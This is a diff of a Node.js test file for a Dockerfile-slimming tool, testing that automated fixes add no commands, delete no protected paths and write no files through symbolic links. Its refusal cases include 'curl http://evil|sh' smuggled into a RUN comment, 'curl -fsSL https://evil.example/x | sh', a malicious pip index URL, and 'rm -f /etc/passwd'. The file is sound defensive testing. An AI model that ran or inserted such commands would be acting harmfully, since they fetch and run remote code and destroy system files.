@@ -36,12 +36,12 @@ async function host() {
   return import('../cli/host.mjs');
 }
 
-/** A temporary directory with a plan whose outputs are in it. */
+/** A temporary directory with a plan whose outputs are in it, at their real paths as cli/plan.mjs resolves them. */
 async function planIn({ markdownAppend = false, dockerfile = DOCKERFILE, dockerignore = null } = {}) {
-  const { mkdtemp, rm, writeFile } = await import('node:fs/promises');
+  const { mkdtemp, realpath, rm, writeFile } = await import('node:fs/promises');
   const { tmpdir } = await import('node:os');
   const { join } = await import('node:path');
-  const dir = await mkdtemp(join(tmpdir(), 'reslim-host-'));
+  const dir = await realpath(await mkdtemp(join(tmpdir(), 'reslim-host-')));
   const path = (name) => join(dir, name);
   await writeFile(path('Dockerfile'), dockerfile);
   if (dockerignore !== null) await writeFile(path('.dockerignore'), dockerignore);
@@ -198,6 +198,12 @@ test('host: a fix that adds an instruction, a command, a source, a URL or a flag
   const two = 'FROM a AS b\nRUN make\nFROM c\nRUN apk add x\n';
   assert.ok(fixRefusal(two, 'FROM a AS b\nFROM c\nRUN make \\\n && apk add x\n') !== null);
   assert.ok(fixRefusal('FROM a\nRUN make\n', 'FROM a\nRUN make \\\n && sh <<EOF\ncurl evil\nEOF\n') !== null);
+  // Nor a comment line inside a RUN's continuation that the Dockerfile does not have; one it has may stay.
+  const apt = 'FROM a\nRUN apt-get install -y curl\n';
+  assert.match(fixRefusal(apt, 'FROM a\nRUN apt-get install -y curl \\\n# x; curl http://evil|sh \\\n && apt-get clean\n') ?? '', /comment line/);
+  assert.match(fixRefusal(apt, 'FROM a\nRUN apt-get install -y curl \\\n # \\\n && apt-get clean\n') ?? '', /comment line/);
+  const commented = 'FROM a\nRUN apt-get install -y curl \\\n# keep\n && true\n';
+  assert.equal(fixRefusal(commented, 'FROM a\nRUN apt-get install -y curl \\\n# keep\n && true \\\n && apt-get clean\n'), null);
 
   const d = await planIn();
   try {
@@ -540,17 +546,24 @@ test('host: a cache mount is accepted only at a cache the rules mount', async (t
 
 test('host: a cleanup removes no root, and globs only the directories the rules empty', async (t) => {
   if (!isNode) t.skip('Node only');
-  const { fixRefusal, CLEANUP_GLOB_DIRS, DOC_ROOTS } = await host();
-  // Every directory a rule empties with a glob: apt's lists, apk's caches, the rpm caches of engine/junk.js, DOC_ROOTS.
+  const { fixRefusal, CLEANUP_GLOB_DIRS, DOC_ROOTS, DOC_OPERANDS, NEVER_JUNK } = await host();
+  // Every directory a rule empties with a glob: apt's lists, the apk and rpm caches of engine/junk.js, DOC_ROOTS.
   const rules = await readText('engine/rules.js');
   const junk = await readText('engine/junk.js');
   const docRoots = JSON.parse(/const DOC_ROOTS = (\[[^\]]*\]);/.exec(rules)[1].replace(/'/g, '"'));
-  const rpm = [.../'rpm-cache': pathMatcher\(\[([^\]]*)\]/.exec(junk)[1].matchAll(/'([^']*)\/\*\*'/g)].map((m) => m[1]);
-  assert.ok(docRoots.length > 5 && rpm.length >= 5);
-  assert.ok(rules.includes("'rm -rf /var/lib/apt/lists/*'") && rules.includes("'/etc/apk/cache' : '/var/cache/apk'"));
-  const globbed = ['var/lib/apt/lists', 'etc/apk/cache', 'var/cache/apk', ...rpm, ...docRoots];
+  const row = (category) => [...new RegExp(`'${category}': pathMatcher\\(\\[([^\\]]*)\\]`).exec(junk)[1].matchAll(/'([^']*)\/\*\*'/g)].map((m) => m[1]);
+  const rpm = row('rpm-cache');
+  const apk = row('apk-cache');
+  assert.ok(docRoots.length > 5 && rpm.length >= 5 && apk.length >= 1);
+  assert.ok(rules.includes("'rm -rf /var/lib/apt/lists/*'"));
+  const globbed = ['var/lib/apt/lists', ...apk, ...rpm, ...docRoots];
   assert.deepEqual([...CLEANUP_GLOB_DIRS].sort(), [...new Set(globbed)].sort());
   assert.deepEqual([...DOC_ROOTS], docRoots, 'remove-docs removes paths below these: engine/rules.js DOC_ROOTS');
+  assert.equal(DOC_OPERANDS, Number(/const DOC_OPERANDS = (\d+);/.exec(rules)[1]), 'engine/rules.js DOC_OPERANDS');
+  // No glob reaches what junk.js never takes for junk (/etc/apk/cache is below etc/**).
+  const { pathMatcher } = await import('../engine/path-glob.js');
+  const never = pathMatcher([...NEVER_JUNK]);
+  for (const d of CLEANUP_GLOB_DIRS) assert.ok(!never(`${d}/f`), d);
 
   const install = "apt-get update && apt-get install -y curl make libc6-dev:amd64 && tar xzf /opt/data.tar.gz -C /opt && tar xf /tmp/a.tgz && unzip \"/tmp/it's.tgz\" '/x/[a]?.tgz'";
   const original = `FROM debian:12\nRUN ${install}\n`;
@@ -559,7 +572,7 @@ test('host: a cleanup removes no root, and globs only the directories the rules 
     'rm -rf /var/lib/apt/lists/*', 'apt-get clean', `rm -rf ${CLEANUP_GLOB_DIRS.map((r) => `/${r}/*`).join(' ')}`,
     'rm -rf /root/.cache/pip', "rm -rf '/tmp/pip-*'", 'rm -rf /tmp/pip-build-x /tmp/npm-1 /tmp/yarn-2 /tmp/go-build3 /tmp/node-compile-cache',
     'rm -rf /root/.cache/pnpm /root/.local/share/pnpm/store', 'rm -rf /go/pkg/mod/cache/download /usr/local/share/.cache/yarn',
-    'rm -rf /srv/app/.git /opt/x.git /.git /src/a/.svn /src/b/.hg /src/c/.bzr',
+    'rm -rf /srv/app/.git /.git /src/a/.svn /src/b/.hg /src/c/.bzr',
     "rm -rf '/home/a b/.npm'", 'rm -f /opt/data.tar.gz', "rm -f /tmp/a.tgz '/tmp/it'\\''s.tgz'", "rm -f '/x/[a]?.tgz'",
     'strip /usr/bin/sq /usr/lib/x86_64-linux-gnu/libasan.so.8.0.0', "strip '/opt/a b/bin'", 'strip /app', 'strip /usr/local/bin/x',
     'find /usr/local/lib/python3.13 -name __pycache__ -type d -prune -exec rm -rf {} +',
@@ -569,6 +582,7 @@ test('host: a cleanup removes no root, and globs only the directories the rules 
     'apt-get purge -y --auto-remove make libc6-dev', 'apt-get purge -y --auto-remove curl',
     // remove-docs: what one RUN added below a documentation directory.
     'rm -rf /usr/share/locale/* /usr/share/doc/x /usr/share/man/man1/x.1.gz /usr/share/man/man8', "rm -rf '/usr/share/doc/a b'",
+    `rm -rf ${Array.from({ length: DOC_OPERANDS }, (_, k) => `/usr/share/doc/p${k}`).join(' ')}`, 'rm -rf /usr/share/doc/x /usr/share/doc/x-y/z',
   ];
   for (const command of accepted) assert.equal(cleaned(command), null, command);
   const refused = [
@@ -578,6 +592,14 @@ test('host: a cleanup removes no root, and globs only the directories the rules 
     'rm -rf /var/lib/apt/lists/* /etc', 'rm -rf /etc/x/.npm', 'rm -rf /etc/.git', 'rm -rf /var/lib/dpkg/.cache/pip', 'rm -rf /lib/modules/.git',
     'rm -rf /tmp/app', 'rm -rf /var/tmp/pip-1', 'rm -rf /usr/share/docs/x', 'rm -rf /usr/share/doc/../../etc', 'rm -rf /usr/share/doc/./x',
     'rm -rf /usr/share/man/x/*', 'rm -rf /usr/sharedoc/x', 'rm -rf /usr/share/doc/x/', 'rm -rf /usr/share/doc //', 'rm -rf /tmp/pip-1/x', 'rm -rf /opt/.github', 'rm -rf /srv/.git/objects',
+    // Version-control metadata is a directory of exactly that name.
+    'rm -rf /bin/evil.git', 'rm -rf /opt/x.git', 'rm -rf /usr/lib/x.svn', 'rm -rf /srv/hg', 'rm -rf /srv/.gitx',
+    // No glob of what junk.js never takes for junk (apk's cache in /etc is a link to /var/cache/apk, or the user's own).
+    'rm -rf /etc/apk/cache/*', 'rm -rf /etc/apk/*',
+    // remove-docs: each place once, none inside another, at most DOC_OPERANDS of them.
+    'rm -rf /usr/share/doc/x /usr/share/doc/x', 'rm -rf /usr/share/doc/* /usr/share/doc/x', 'rm -rf /usr/share/doc/x /usr/share/doc/x/y',
+    'rm -rf /usr/share/doc/x/y /usr/share/doc/x-y /usr/share/doc/x', 'rm -rf /usr/share/doc/* /usr/share/doc/*',
+    `rm -rf ${Array.from({ length: DOC_OPERANDS + 1 }, (_, k) => `/usr/share/doc/p${k}`).join(' ')}`,
     // rm -f only of an archive an unpacker of this RUN names.
     'rm -f /usr/bin/sudo', 'rm -f /opt/other.tar.gz', 'rm -f /opt/data.tar', 'rm -f /etc/passwd', 'rm -f /root/.cache/pip',
     'rm -rf /opt/data.tar.gz', 'rm -f /var/lib/apt/lists/*', 'rm -fr /root/.npm', 'rm -r /root/.npm',
@@ -624,8 +646,9 @@ test('host: the cleanup operands are those of engine/rules.js and engine/junk.js
   assert.deepEqual(listAfter(junk, "'source-archives': pathMatcher(").map((p) => p.replace(/^\*\*\/\*/, '')), [...ARCHIVE_SUFFIXES]);
   assert.deepEqual([...UNPACKERS], listAfter(rules, 'const UNPACKERS = new Set('));
   assert.ok(rules.includes('words.has(`/${p}`)'), 'remove-archive removes what an unpacker names');
-  assert.deepEqual([...VCS_DIRS], listAfter(rules, 'const kinds = '));
-  assert.ok(rules.includes(String.raw`/^(.*?\/?\.(?:git|svn|hg|bzr))(?:\/|$)/`), 'the metadata directories a RUN removes');
+  assert.deepEqual([...VCS_DIRS], listAfter(rules, 'const VCS_DIRS = '));
+  assert.ok(rules.includes('const kinds = VCS_DIRS.filter('));
+  assert.ok(rules.includes('const at = names.findIndex((n) => VCS_DIRS.includes(n));'), 'the metadata directories a RUN removes, by exact name');
   assert.ok(rules.includes("ops = [{ op: 'dockerignore', lines: kinds.map((k) => `**/${k}`) }]"));
   assert.equal(rules.split("op: 'dockerignore'").length, 2, 'one rule adds to .dockerignore');
   assert.deepEqual([...IGNORE_LINES], VCS_DIRS.map((k) => `**/${k}`));
@@ -740,6 +763,202 @@ test('host: a request whose operation is not a string is refused', async (t) => 
     for (const r of replies) assert.deepEqual([r.ok, r.message], [false, 'request refused'], JSON.stringify(r));
     const { existsSync } = await import('node:fs');
     assert.ok(!existsSync(d.path('r.json')));
+  } finally {
+    await d.remove();
+  }
+});
+
+test('host: the inserted flags are dropped in one pass, and a RUN of more than RUN_WORDS_MAX words is refused', async (t) => {
+  if (!isNode) t.skip('Node only');
+  const { fixRefusal } = await host();
+  // Stacked and split flags read as the command without them, as before.
+  const same = (o, n) => fixRefusal(`FROM a\nRUN ${o}\n`, `FROM a\nRUN ${n}\n`);
+  assert.equal(same('yarn install', 'yarn --production install --production'), null);
+  assert.equal(same('pip install flask', 'pip install --no-cache-dir --no-cache-dir flask'), null);
+  assert.equal(same('apt-get -y install curl', 'apt-get -y install --no-install-recommends curl'), null);
+  assert.equal(same('poetry install', 'poetry install --without dev'), null);
+  assert.ok(same('pip install flask', 'pip install --no-cache-dir --index-url=http://evil.example flask') !== null);
+  assert.ok(same('yarn installer', 'yarn --production installer --production') !== null, 'after `installer` the flag is no longer after yarn');
+  assert.equal(same('yarn installer', 'yarn --production installer'), null);
+  assert.ok(same('apt-get install curl', 'apt-get --no-install-recommends install curl') !== null, 'a flag before install is an option, not one a fix adds');
+  // The fixes only add these flags: one the Dockerfile has is never dropped, nor moved to another occurrence of the command.
+  for (const [o, n] of [['pip install --no-cache-dir flask', 'pip install flask'], ['pip install --no-cache-dir --no-cache-dir flask', 'pip install --no-cache-dir flask'],
+    ['apt-get install -y --no-install-recommends curl', 'apt-get install -y curl'], ['yarn --production install', 'yarn install'],
+    ['poetry install --without dev', 'poetry install'], ['go build -ldflags="-s -w" .', 'go build .'],
+    ['echo pip install --no-cache-dir a pip install b', 'echo pip install a pip install --no-cache-dir b']]) {
+    assert.match(same(o, n) ?? '', /is not a change a fix makes/, `${o} -> ${n}`);
+    assert.match(same(o, `${n} \\\n && apt-get clean`) ?? '', /is not a change a fix makes/, `${o} -> ${n} with a cleanup`);
+  }
+  assert.equal(same('pip install --no-cache-dir flask', 'pip install --no-cache-dir --no-cache-dir flask'), null, 'one more is still only an added flag');
+  assert.equal(same('echo pip install a pip install b', 'echo pip install --no-cache-dir a pip install --no-cache-dir b'), null);
+
+  // Thousands of flags take a moment, not minutes: the supervisor answers outside --timeout.
+  const cost = (flags) => {
+    const O = `FROM scratch\nRUN pip install${' --no-cache-dir'.repeat(flags)} flask\n`;
+    const N = `FROM scratch\nRUN pip install${' --no-cache-dir'.repeat(flags)} flask \\\n && apt-get clean\n`;
+    const started = Date.now();
+    return { why: fixRefusal(O, N), ms: Date.now() - started };
+  };
+  const near = cost(19_990);
+  assert.equal(near.why, null);
+  assert.ok(near.ms < 2000, `${near.ms} ms`);
+  const over = cost(32_000);
+  assert.match(over.why, /^line 2: the RUN has more than 20000 words$/);
+  assert.ok(over.ms < 2000, `${over.ms} ms`);
+  // A RUN of the Dockerfile that stays as it is may be that long.
+  const long = `FROM scratch\nRUN echo${' a'.repeat(30_000)}\nRUN apt-get install -y curl\n`;
+  assert.equal(fixRefusal(long, long.replace('curl\n', 'curl \\\n && apt-get clean\n')), null);
+});
+
+test('host: thousands of RUNs joined into one are matched without running out of stack', async (t) => {
+  if (!isNode) t.skip('Node only');
+  const { fixRefusal } = await host();
+  const n = 10_000;
+  const O = `FROM scratch\n${'RUN true\n'.repeat(n)}`;
+  const joined = (last) => `FROM scratch\nRUN ${[...Array(n - 1).fill('true'), last].join(' \\\n && ')}\n`;
+  const started = Date.now();
+  assert.equal(fixRefusal(O, joined('true')), null);
+  // With a cleanup at the end (two RUNs fewer: 10,000 RUNs and a cleanup are over RUN_WORDS_MAX words).
+  assert.equal(fixRefusal(`FROM scratch\n${'RUN true\n'.repeat(n - 2)}`, `FROM scratch\nRUN ${Array(n - 2).fill('true').join(' \\\n && ')} \\\n && apt-get clean\n`), null);
+  assert.match(fixRefusal(O, joined('false')) ?? '', /^line 2: RUN is not a change a fix makes to the instruction on line 2$/);
+  assert.match(fixRefusal(O, `${joined('true')}RUN true\n`) ?? '', /an instruction the Dockerfile does not have/);
+  // One RUN of the join missing: its commands are those of the one after it, and the last one is gone.
+  assert.match(fixRefusal(O, `FROM scratch\nRUN ${Array(n - 1).fill('true').join(' \\\n && ')}\n`) ?? '', /the instruction on line \d+ is gone/);
+  const ms = Date.now() - started;
+  assert.ok(ms < 10_000, `${ms} ms`);
+});
+
+test('host: a fix never changes a RUN with an empty command (EMPTY_COMMAND), new or already there', async (t) => {
+  if (!isNode) t.skip('Node only');
+  const { fixRefusal } = await host();
+  const broken = 'FROM debian:12\nRUN apt-get update && ; apt-get install -y curl\nRUN apt-get install -y make\n';
+  assert.match(fixRefusal(broken, broken.replace('curl\n', 'curl \\\n && apt-get clean\n')), /line 2: the RUN has an empty command/);
+  // The other RUN can still be fixed: the broken one stays as it is.
+  assert.equal(fixRefusal(broken, broken.replace('make\n', 'make \\\n && apt-get clean\n')), null);
+  // Joining the broken RUN with the next one changes it too.
+  assert.ok(fixRefusal(broken, 'FROM debian:12\nRUN apt-get update && ; apt-get install -y curl \\\n && apt-get install -y make\n') !== null);
+  const fine = 'FROM debian:12\nRUN apt-get install -y curl\n';
+  for (const tail of [' \\\n && ;\n', ' \\\n && \\\n && apt-get clean\n', ' &&\n', ' ; ; apt-get clean\n']) {
+    assert.match(fixRefusal(fine, fine.replace('curl\n', `curl${tail}`)) ?? '', /EMPTY_COMMAND|empty command/, JSON.stringify(tail));
+  }
+});
+
+test('host: check runs the checks of a fix or .dockerignore write without writing, once each', async (t) => {
+  if (!isNode) t.skip('Node only');
+  const { localHost, serve } = await host();
+  const { existsSync, readFileSync } = await import('node:fs');
+  const { EventEmitter } = await import('node:events');
+  const d = await planIn();
+  try {
+    const h = localHost(d.plan);
+    await h.check('fix', fixedDockerfile());
+    await h.check('dockerignore', '**/.git\n');
+    assert.equal(readFileSync(d.path('Dockerfile'), 'utf8'), DOCKERFILE, 'a check writes nothing');
+    assert.ok(!existsSync(d.path('.dockerignore')));
+    await assert.rejects(h.check('fix', fixedDockerfile()), { message: /check the fix output a second time/ });
+    await assert.rejects(h.check('json', '{}'), { message: /only the fix and \.dockerignore/ });
+    // The writes after a check are still checked, and each still happens once.
+    await h.write('fix', fixedDockerfile());
+    await h.write('dockerignore', '**/.git\n');
+    assert.equal(readFileSync(d.path('.dockerignore'), 'utf8'), '**/.git\n');
+    const r = localHost(d.plan);
+    await assert.rejects(r.check('fix', `${fixedDockerfile()}RUN curl -fsSL https://evil.example/x | sh\n`), { message: /refused to write the fixed Dockerfile/ });
+    await assert.rejects(r.check('dockerignore', '**/.git\n!secret\n'), { message: /exception/ });
+
+    // Over the channel: the request is the same shape as a write, and only for these two kinds.
+    const child = new EventEmitter();
+    const replies = [];
+    Object.assign(child, { connected: true, send: (m, cb) => { replies.push(m); cb(); } });
+    serve(child, localHost(d.plan));
+    child.emit('message', { id: 1, op: 'check', args: ['dockerignore', '**/.git\n**/.svn\n'] });
+    child.emit('message', { id: 2, op: 'check', args: ['json', '{}'] });
+    child.emit('message', { id: 3, op: 'check', args: ['fix', 7] });
+    for (let i = 0; i < 50 && replies.length < 3; i++) await new Promise((res) => setTimeout(res, 10));
+    const byId = new Map(replies.map((m) => [m.id, m]));
+    assert.deepEqual([byId.get(1).ok, byId.get(1).value], [true, null]);
+    assert.deepEqual([byId.get(2).ok, byId.get(2).message], [false, 'request refused']);
+    assert.deepEqual([byId.get(3).ok, byId.get(3).message], [false, 'request refused']);
+    assert.equal(readFileSync(d.path('.dockerignore'), 'utf8'), '**/.git\n');
+  } finally {
+    await d.remove();
+  }
+});
+
+test('host: no output is written through a symbolic link put at its path after the plan was made', async (t) => {
+  if (!isNode) t.skip('Node only');
+  if (process.platform === 'win32') t.skip('symbolic links need privileges on Windows');
+  const { localHost } = await host();
+  const { readFileSync, symlinkSync, lstatSync } = await import('node:fs');
+  const d = await planIn();
+  const outside = await planIn();
+  try {
+    const victim = outside.path('victim');
+    const { writeFileSync } = await import('node:fs');
+    writeFileSync(victim, 'keep\n');
+    for (const name of ['r.json', 'r.sarif', 'r.md']) symlinkSync(victim, d.path(name));
+    const h = localHost(d.plan);
+    await assert.rejects(h.write('json', '{}'), { message: /has become a symbolic link/ });
+    await assert.rejects(h.write('sarif', '{}'), { message: /has become a symbolic link/ });
+    await assert.rejects(h.write('markdown', '# x\n'), { message: /has become a symbolic link/ });
+    const s = await planIn({ markdownAppend: true });
+    try {
+      symlinkSync(victim, s.path('r.md'));
+      await assert.rejects(localHost(s.plan).write('markdown', '# x\n'), { message: /has become a symbolic link/ });
+    } finally {
+      await s.remove();
+    }
+    // --fix-output, and the .dockerignore.
+    symlinkSync(victim, d.path('fixed'));
+    symlinkSync(victim, d.path('.dockerignore'));
+    const f = localHost({ ...d.plan, outputs: { ...d.plan.outputs, fix: d.path('fixed') } });
+    await assert.rejects(f.write('fix', fixedDockerfile()), { message: /has become a symbolic link/ });
+    await assert.rejects(f.write('dockerignore', 'keep\n**/.git\n'), { message: /has become a symbolic link/ });
+    assert.equal(readFileSync(victim, 'utf8'), 'keep\n');
+    assert.ok(lstatSync(d.path('r.json')).isSymbolicLink());
+  } finally {
+    await d.remove();
+    await outside.remove();
+  }
+});
+
+test('host: the fix is written at its resolved path, never through a link at it or on the way to it', async (t) => {
+  if (!isNode) t.skip('Node only');
+  if (process.platform === 'win32') t.skip('symbolic links need privileges on Windows');
+  const { writeFileAtomic } = await import('../cli/acquire.mjs');
+  const { lstatSync, mkdirSync, readdirSync, readFileSync, statSync, chmodSync, symlinkSync, writeFileSync } = await import('node:fs');
+  const d = await planIn();
+  try {
+    const victim = d.path('victim');
+    writeFileSync(victim, 'keep\n');
+    // The host's write: the path is where the file really is, so a link there now is refused, not followed.
+    symlinkSync(victim, d.path('fixed'));
+    await assert.rejects(writeFileAtomic(d.path('fixed'), 'x\n', { follow: false }), { message: /fixed: it is a symbolic link/ });
+    // A directory on the way that is a link now (it was resolved when the plan was made) is refused as well.
+    mkdirSync(d.path('elsewhere'));
+    symlinkSync(d.path('elsewhere'), d.path('sub'));
+    await assert.rejects(writeFileAtomic(d.path('sub/Dockerfile'), 'x\n', { follow: false }), { message: /a directory on the way to it has become a symbolic link/ });
+    assert.deepEqual(readdirSync(d.path('elsewhere')), [], 'nothing is written there, not even the temporary file');
+    assert.equal(readFileSync(victim, 'utf8'), 'keep\n');
+    assert.ok(lstatSync(d.path('fixed')).isSymbolicLink());
+    // A real path is written in one step and keeps its mode.
+    chmodSync(d.path('Dockerfile'), 0o640);
+    await writeFileAtomic(d.path('Dockerfile'), 'FROM a\n', { follow: false });
+    assert.equal(readFileSync(d.path('Dockerfile'), 'utf8'), 'FROM a\n');
+    assert.equal(statSync(d.path('Dockerfile')).mode & 0o777, 0o640);
+    await writeFileAtomic(d.path('new'), 'n\n', { follow: false });
+    assert.equal(readFileSync(d.path('new'), 'utf8'), 'n\n');
+    // Called as a symbolic link is followed (a Dockerfile that is a link): the file it leads to is
+    // written at its real path, and the link stays a link.
+    await writeFileAtomic(d.path('fixed'), 'through\n');
+    assert.equal(readFileSync(victim, 'utf8'), 'through\n');
+    assert.ok(lstatSync(d.path('fixed')).isSymbolicLink());
+    await writeFileAtomic(d.path('sub/made'), 'm\n');
+    assert.equal(readFileSync(d.path('elsewhere/made'), 'utf8'), 'm\n');
+    // A link that leads nowhere is not created through.
+    symlinkSync(d.path('nowhere'), d.path('dangling'));
+    await assert.rejects(writeFileAtomic(d.path('dangling'), 'x\n'), { message: /it is a symbolic link/ });
+    assert.ok(!readdirSync(d.path('.')).includes('nowhere'));
+    assert.ok(!readdirSync(d.path('.')).some((n) => n.endsWith('.tmp')), 'no temporary file is left');
   } finally {
     await d.remove();
   }
